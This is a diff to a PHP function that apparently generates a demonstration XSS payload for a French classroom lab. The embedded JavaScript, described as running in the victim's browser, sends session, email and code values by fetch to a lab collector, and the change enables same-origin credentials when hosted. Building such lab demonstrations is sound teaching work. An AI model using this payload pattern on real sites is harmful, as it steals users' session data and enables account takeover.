@@ -5,7 +5,8 @@ declare(strict_types=1);
 function demo_payload(string $mode, bool $automatic = false): string
 {
     $cookie = MODES[$mode]['cookie'];
-    $destination = collector_url() . '/collecte';
+    $destination = collector_route('/collecte');
+    $credentials = hosted_mode() ? 'same-origin' : 'omit';
     $javascript = <<<JS
 (() => {
   // Ce code s'exécute DANS le navigateur de la victime.
@@ -20,16 +21,16 @@ function demo_payload(string $mode, bool $automatic = false): string
   const resultat = document.querySelector('[data-xss-resultat]');
   resultat.textContent = 'Script exécuté · envoi en cours…';
 
-  // Envoi uniquement au collecteur local. Aucun cookie n'est joint automatiquement.
+  // Envoi au collecteur du TP. En hébergement, l'authentification de classe reste limitée à cette origine.
   fetch('$destination', {
     method: 'POST',
     mode: 'no-cors',
-    credentials: 'omit',
+    credentials: '$credentials',
     body: new URLSearchParams({ mode: '$mode', session, email, code })
   }).then(() => {
-    resultat.textContent = 'Script exécuté · requête envoyée au collecteur local.';
+  resultat.textContent = 'Script exécuté · requête envoyée au collecteur du TP.';
   }).catch(() => {
-    resultat.textContent = 'Script exécuté, mais collecteur local inaccessible.';
+    resultat.textContent = 'Script exécuté, mais collecteur du TP inaccessible.';
   });
 })();
 JS;
